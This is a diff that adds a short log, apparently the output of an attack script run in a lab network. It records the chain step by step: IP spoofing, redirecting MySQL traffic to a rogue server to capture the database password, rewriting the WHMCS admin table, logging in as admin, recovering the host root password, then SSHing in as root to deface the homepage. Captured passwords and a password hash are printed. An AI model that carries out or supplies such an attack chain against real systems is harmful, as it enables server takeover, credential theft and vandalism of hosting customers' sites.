@@ -1,0 +1,13 @@
+[*] adapter='VMware Network Adapter VMnet1' mac=00:50:56:c0:00:01 ip=192.168.100.128
+[*] cloud mac=02:42:c0:a8:64:64 db mac=02:42:c0:a8:64:65
+[*] phase 1: claim 192.168.100.101, portproxy 3306 -> rogue 13306, trigger http://192.168.100.100/
+[+] DB password = A1KPK6J3PQb6wpdpVPZ0Oy9ZKA7lrnNVOo4aAuoZlE8HNGM0q4HOQdcg7kAvVezV
+[*] phase 2: claim 192.168.100.100 toward 192.168.100.101, update tbladmins
+[*] db user: [b'\x15cloud@192.168.100.100']
+[+] admin row: [b'\x011\x05admin<$2y$10$RpzBPJB5ZDFP9xHOt7GmS.FIVKmVXRcUo9h0bf6T6yQvC8JmDHN3G']
+[*] cloud restored
+[*] phase 3: WHMCS admin login
+[+] admin login OK
+[+] host root password = 5oWTVVCMcxaw3STaG88RYKQUbeDIhBiAH5ByIavYgBFdzgKFgNzIKBLAL1DdyMAv
+[*] phase 4: ssh root@192.168.100.123 and write page
+[+] homepage defaced: True
